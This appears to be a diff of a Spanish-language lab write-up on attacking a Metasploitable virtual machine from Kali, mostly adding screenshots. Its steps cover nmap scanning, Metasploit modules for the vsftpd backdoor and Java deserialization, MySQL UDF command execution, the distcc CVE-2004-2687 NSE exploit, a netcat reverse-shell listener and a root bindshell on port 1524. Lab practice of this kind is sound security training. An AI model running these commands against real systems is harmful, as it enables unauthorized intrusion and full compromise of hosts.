@@ -7,7 +7,8 @@ nmap -sn 192.168.43.0/24
 
 sudo nmap -p- --min-rate=10000 10.129.91.73
 sudo nmap -p- -sC -sV -oN tmp.nmap 10.129.91.73
- 
+ <img width="962" height="414" alt="image" src="https://github.com/user-attachments/assets/66cc47f3-79c0-4a71-861b-f75454c22fcb" />
+
 para el Puerto 21/tcp vemos que la versión es un bacdoor conocido cuya vulnerbailidad es CVE-2011-2523 
 Anonymous FTP login allowed - Permite login sin contraseña
 Logged in as ftp - El escaneo pudo loguearse como anónimo
@@ -35,7 +36,9 @@ msf6 > show options
 msf6 > set RHOSTS 192.168.43.144
 msf6 > run
  
+<img width="1055" height="488" alt="image" src="https://github.com/user-attachments/assets/fe0605c3-d44e-44b6-99a9-17463209de91" />
 
+<img width="1055" height="446" alt="image" src="https://github.com/user-attachments/assets/8e51eb8f-2449-457e-9910-f40a807f29c5" />
 
  
 PUERTO 445	
@@ -123,6 +126,7 @@ msf6 > set PAYLOAD java/shell/reverse_tcp
 msf6 > exploit
 Explicación de la deserialización
  
+<img width="489" height="515" alt="image" src="https://github.com/user-attachments/assets/c9a5ab5f-7d59-41c3-bb4e-f0fb339399ff" />
 
 PUERTO 1524
 ¿Qué es un "bindshell"?
@@ -199,6 +203,7 @@ ps auxf
 # 8. Puedes conectarte a otros servicios internamente
 nc localhost 3306  # Conectarte al MySQL aunque esté bloqueado externamente
  
+<img width="567" height="826" alt="image" src="https://github.com/user-attachments/assets/ca795a82-a6a5-4047-b8dc-b6bc82fdb1a5" />
 
 Puerto 3306 - MySQL 5.0.51a-3ubuntu5
  UDF Injection - La más peligrosa
@@ -260,6 +265,7 @@ msf6 > search mysql
 msf6 > use auxiliary/scanner/mysql/mysql_login  # Para brute force
 msf6 > use exploit/linux/mysql/mysql_yassl_getname  # Buffer overflow
 msf6 > use exploit/multi/mysql/mysql_udf_payload   # UDF injection
+
 # Ejemplo conceptual (no funciona directamente)
 mysql> CREATE FUNCTION sys_exec RETURNS STRING SONAME 'lib_mysqludf_sys.so';
 mysql> SELECT sys_exec('whoami > /tmp/test.txt');
@@ -299,6 +305,7 @@ msf6 > set RHOSTS 192.168.43.144
 msf6 > set USERNAME root
 msf6 > set PASSWORD 
 msf6 > exploit
+<img width="1043" height="373" alt="image" src="https://github.com/user-attachments/assets/dee65059-eeac-4d2b-9af3-a39e9bdf3660" />
 
  
 Puerto 5900 - VNC (Virtual Network Computing) Protocol 3.3
@@ -389,19 +396,24 @@ El backdoor estaba en el código fuente:
 #define DEBUG3_DOLOG_SYSTEM(x) system(x)
 // La macro ejecutaba cualquier cosa que llegara
 
+<img width="503" height="451" alt="image" src="https://github.com/user-attachments/assets/ba74de25-4cc6-4a86-a75c-ac49fef1c052" />
 
  
 Para conocer nuestra IP (IP DE DESTINO). También puede usar netdiscover para escanear un rango de direcciones IP en busca del host de destino. Utilice cualquiera de los siguientes comandos:
 sudo su
 netdiscover -r  192.168.43.0/24
- 
+<img width="1055" height="193" alt="image" src="https://github.com/user-attachments/assets/f7b59478-0213-4c1c-8652-2e003c94927f" />
+
 en la imagen podemos ubicar las siguiente maquinas
 SOURCE:  192.168.43.133 ---> KALI
 TARGET:  192.168.43.144  ---> METASPLOITABLE
 
 Cual es el Sistema objetivo
 nmap -O 192.168.43.144  
- 
+ <img width="933" height="777" alt="image" src="https://github.com/user-attachments/assets/e0e539fe-6e3c-4aad-bded-1194d157245a" />
+
+<img width="911" height="944" alt="image" src="https://github.com/user-attachments/assets/f8975abc-6cd7-4c5d-9915-237d197fdd7c" />
+<img width="793" height="151" alt="image" src="https://github.com/user-attachments/assets/ccbc4753-a24f-4008-a3d6-a12aa5012d0b" />
 
  
 
@@ -411,27 +423,34 @@ nmap -sV  192.168.43.144
 
 ahora vamos a escanear todo los puertos 
 nmap -sV  192.168.43.144  -p-
- 
+<img width="981" height="938" alt="image" src="https://github.com/user-attachments/assets/c27a711a-6598-4b2f-97bf-f74875c486f4" />
+
 y tambien podemos escanear solo los puertos
 nmap -sV  -p21,80 192.168.43.144  
- 
+<img width="886" height="301" alt="image" src="https://github.com/user-attachments/assets/36928691-14c5-4762-a18c-f66a51167c8c" />
+
 
 nmap -T4 -A -v -p- 192.168.43.144
- 
+<img width="1026" height="816" alt="image" src="https://github.com/user-attachments/assets/5396ce2c-7564-43d0-b3d4-02db1a11809a" />
+
 con el resultado anterior hacemos un scaneo ftp
 ftp 192.168.43.144
 intente iniciar sesión en FTP utilizando una conexión anónima (USUARIO: Anonymous CONTRASEÑA: solo enter)
+<img width="763" height="616" alt="image" src="https://github.com/user-attachments/assets/69a7db1a-767f-4bd3-8702-87ed3121bacc" />
 
  
 
 el escaneo con nmap enviamos los resultados a un archivo XML o TXT.
 nmap -sV -p21,80 192.168.43.144 -oA results.txt
- 
+<img width="847" height="231" alt="image" src="https://github.com/user-attachments/assets/fecbb347-4379-4289-8143-e09a8db7c541" />
+
 
 Con el archivo XML o TXT podemos usar searchsploit para encontrar exploits relacionados por cada servicio.
 searchsploit -x --nmap results.txt.xml
 
- 
+<img width="1050" height="262" alt="image" src="https://github.com/user-attachments/assets/6658ce1c-648b-45f6-a4cf-d310fb690054" />
+<img width="1054" height="318" alt="image" src="https://github.com/user-attachments/assets/caaa1583-adf0-4659-b347-855f5bf3e00d" />
+
  
 
 COMANDOS NSE
@@ -444,19 +463,24 @@ nmap -sV -p53,6000,111,139,25,23,21,22,445,514,513,512,80,1524,1099,2121,3306,36
 
 Tenemos un detalle de cada servicio, analizaremos uno de ellos: distcc
 CRÍTICAS (RCE - Ejecución Remota de Comandos)
- 
- 
+<img width="1049" height="476" alt="image" src="https://github.com/user-attachments/assets/a749e482-a4c4-4aba-a107-3deb33b9e857" />
+<img width="1059" height="180" alt="image" src="https://github.com/user-attachments/assets/48c8be6e-9aa8-4f11-b289-74e1935030fd" />
+
 Ya sabemos que este servicio es vulnerable a la vulnerabilidad CVE 2004-2687. Por lo tanto, necesitamos usar el script nse para analizar y explotar esta vulnerabilidad. Para encontrar la ubicación del script nse, utilice los siguientes comandos.
 Ve a la ubicación de los scripts y busca un script para vsftpd.
 locate "distcc" | grep ".nse"
- 
+<img width="781" height="141" alt="image" src="https://github.com/user-attachments/assets/b0f6773e-c1c0-405f-b93d-aa6ba0ec1654" />
+
 ls -la /usr/share/nmap/scripts/ | grep -i vsftpd
- 
+<img width="1036" height="115" alt="image" src="https://github.com/user-attachments/assets/f301a6c3-8ff8-4df7-a68a-446798744e72" />
+
 Abra el archivo distcc-cve2004-2687.nse y revise el uso del comando.
 mousepad /usr/share/nmap/scripts/distcc-cve2004-2687.nse
- 
+<img width="707" height="611" alt="image" src="https://github.com/user-attachments/assets/ba015a5c-910b-4753-9c81-6e19724e9e60" />
+
 También sabemos que existe un script de nmap que puede usarse para explotar esta vulnerabilidad. Por lo tanto, intentamos usar los scripts con otro comando diferente a id, usamos ifconfig.
- 
+<img width="808" height="609" alt="image" src="https://github.com/user-attachments/assets/eb6bd132-2f25-4e5a-b46e-9a91a98d96a3" />
+
 ¡Funciona!, así que necesitamos el mismo método para obtener una shell inversa con el objetivo.
 Necesitamos usar tres ventanas.
 En la primera ventana, debemos crear un oyente con netcat
@@ -467,4 +491,5 @@ ahora lo ma importante como tenemos el Puerto 1524 el cual se está ejecutando u
 hacemos lo siguiente
 nc 192.168.43.144 1524
 y tenemos root
- 
+<img width="394" height="551" alt="image" src="https://github.com/user-attachments/assets/8bb9c4cf-12a8-4c8e-8819-9bb1049c2dbb" />
+
